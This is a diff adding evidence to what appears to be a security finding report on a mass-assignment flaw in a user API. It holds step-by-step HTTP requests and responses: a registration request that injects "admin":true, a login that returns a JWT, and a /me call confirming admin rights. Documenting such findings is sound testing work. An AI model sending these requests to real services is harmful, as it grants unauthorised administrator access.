@@ -325,3 +325,72 @@ The application allows an attacker to edit the JSON payload during registration 
 2. Log in via POST /users/v1/login with the credentials used during registration and capture the JWT from response
 
 3. Send a GET /me request with the **Authorization: Bearer [TOKEN]** header to verify whether the newly registered account has the **admin: true** field.
+
+**Evidence**
+
+**1. Register a new account**
+
+Request:
+
+POST /users/v1/register HTTP/1.1
+
+Content-Type: application/json
+
+{
+      "email":"test1@test1.com",
+      "password":"[REDACTED]",
+      "username":"test1",
+      "admin":true
+}
+
+Response:
+
+HTTP/1.1 200 OK
+
+{
+      "message":
+      "Successfully registered. Login to receive an auth token.",
+      "status":"success"
+}
+
+**2. Log in and capturing the JWT token**
+
+Request:
+
+POST /users/v1/login HTTP/1.1
+
+Content-Type: application/json
+
+{
+      "password":"[REDACTED]",
+      "username":"test1"
+}
+
+Response:
+
+{
+      "auth_token":"[REDACTED]",
+      "message":"Successfully logged in.",
+      "status":"success"
+}
+
+**3. Verify admin: true field**
+
+Request:
+
+GET /me HTTP/1.1
+
+Authorization: Bearer [REDACTED]
+
+Response:
+
+HTTP/1.1 200 OK
+
+{
+      "data":{
+            "admin":true,
+            "email":"test1@test1.com",
+            "username":"test1"
+      },
+      "status":"success"
+}
